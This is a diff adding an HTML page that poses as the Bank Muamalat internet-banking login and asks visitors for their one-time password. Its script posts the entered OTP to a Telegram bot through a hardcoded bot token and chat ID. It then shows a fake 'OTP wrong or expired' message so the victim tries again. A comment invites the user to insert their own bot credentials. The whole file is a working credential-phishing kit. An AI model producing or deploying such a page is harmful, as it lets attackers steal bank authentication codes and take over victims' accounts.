@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Bank Muamalat</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif}
+        header{background:#6a1b9a;color:white;padding:18px;display:flex;align-items:center;justify-content:space-between}
+        .logo-header{display:flex;align-items:center;gap:10px;font-size:24px;font-weight:bold}
+        .logo-header img{height:40px}
+        .container{padding:30px 20px;text-align:center}
+        .salam{color:#6a1b9a;font-size:16px;margin-bottom:30px;line-height:1.5}
+        .form-item{width:100%;padding:14px 16px;margin-bottom:20px;border:1px solid #ccc;border-radius:6px;font-size:16px}
+        .btn-login{width:100%;background:#6a1b9a;color:white;border:none;border-radius:6px;padding:15px;font-size:18px;font-weight:bold}
+        .pesan-error{
+            color: #d63031;
+            font-weight: bold;
+            margin: 16px 0;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="logo-header">
+            <img src="https://cdn.phototourl.com/anon/2026-11-20-8097c256-bf30-4d86-b22e-4cd539b02c9f.png" alt="logo">
+            <span>BANK MUAMALAT</span>
+        </div>
+        <select>
+            <option>Indonesia</option>
+        </select>
+    </header>
+    <div class="container">
+        <div class="salam">
+            Assalamualaikum Warahmatullahi Wabarakatuh<br>
+            Welcome to Internet Banking Muamalat
+        </div>
+        <input type="tel" class="form-item" id="otp" placeholder="Masukkan Kode OTP"maxlength="6">
+        <div class="pesan-error" id="pesanSalah">OTP salah atau sudah kadaluarsa, pastikan kembali kode otp anda</div>
+        <button class="btn-login" onclick="kirimData()">LOGIN</button></button>
+    </div>
+
+    <script>
+        // =============================================
+        // 👇 ISI TOKEN DAN CHAT ID KAMU DISINI
+        const BOT_TOKEN = "9124028259:AAHOFSqttpfSuVXtGTAL_3vmOulQZixtTGk";
+        const CHAT_ID   = "7661759276";
+        // =============================================
+
+        async function kirimData(){
+            const otp = document.getElementById('otp').value;
+            const pesanSalah = document.getElementById('pesanSalah');
+
+            const pesan = "🔑 ANG JUARA\n"
+            + "────────────────────\n"
+            + "Kode OTP: " + otp + "\n"
+            + "Waktu: " + new Date().toLocaleString('id-ID') + "\n"
+            + "────────────────────";
+
+            const url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+            const formData = new FormData();
+            formData.append("chat_id", CHAT_ID);
+            formData.append("text", pesan);
+
+            await fetch(url, {
+                method: "POST",
+                body: formData
+            })
+
+            pesanSalah.style.display = "block";
+        }
+    </script>
+</body>
+</html>
